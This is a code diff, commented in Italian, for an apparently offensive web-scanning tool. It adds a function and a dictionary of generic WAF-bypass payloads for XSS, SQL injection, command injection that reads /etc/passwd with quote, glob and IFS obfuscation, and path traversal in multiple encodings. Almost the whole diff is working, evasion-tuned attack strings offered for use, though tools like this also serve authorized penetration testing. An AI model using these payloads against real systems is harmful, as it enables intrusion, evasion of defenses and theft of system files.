@@ -95,3 +95,56 @@ def traversal_payloads(limit: int = 80) -> list:
         return list(allp)
     stride = max(1, len(allp) // limit)
     return list(allp[::stride])[:limit]
+
+
+# Payload GENERICI cross-WAF (#61): offuscazioni ampiamente efficaci, NON
+# vendor-specifiche. Fallback quando il traceroute rileva un WAF ma non c'è un
+# pack vendor per quella classe (naxsi/azure_waf/paloalto/radware/sophos/...).
+# Tecniche: comment-insertion, case-mix, encoding multiplo, equivalenze
+# sintattiche, IFS/glob per RCE. Candidati: conferma ai motori context.
+_GENERIC_WAF_PAYLOADS = {
+    'xss': [
+        "<svg/onload=alert(1)>",
+        "<svg onload=alert&#40;1&#41;>",
+        "<img src=x onerror=alert(1)>",
+        "<ScRiPt>alert(1)</ScRiPt>",
+        "<details/open/ontoggle=alert(1)>",
+        '"><svg/onload=confirm(1)>',
+        "<a href=javascript:alert(1)>x</a>",
+        "%3Csvg%2Fonload%3Dalert(1)%3E",
+    ],
+    'sqli': [
+        "' OR '1'='1",
+        "' OR 1=1-- -",
+        "'/**/OR/**/1=1-- -",
+        "' oR 1=1#",
+        "'||1=1-- -",
+        "1' AND SLEEP(5)-- -",
+        "' UNION/**/SELECT/**/NULL-- -",
+        "%27%20OR%201=1--%20-",
+    ],
+    'rce': [
+        ";id",
+        "|id",
+        "$(id)",
+        "`id`",
+        ";cat /etc/passwd",
+        ";c'a't /e't'c/pa's'swd",
+        "/???/??t /???/??ss??",
+        ";${IFS}cat${IFS}/etc/passwd",
+    ],
+    'lfi': [
+        "../../../../../../etc/passwd",
+        "..%2f..%2f..%2f..%2f..%2fetc%2fpasswd",
+        "....//....//....//....//etc/passwd",
+        "%252e%252e%252f%252e%252e%252fetc%252fpasswd",
+        "/etc/passwd%00",
+        "..%c0%af..%c0%af..%c0%afetc/passwd",
+    ],
+}
+
+
+def generic_waf_payloads(vuln_class, limit: int = 12) -> list:
+    """Offuscazioni GENERICHE cross-WAF per la classe. Fallback quando non c'è
+    un pack vendor-specifico ma un WAF è presente. [] per classi non servite."""
+    return list(_GENERIC_WAF_PAYLOADS.get(vuln_class, []))[:limit]
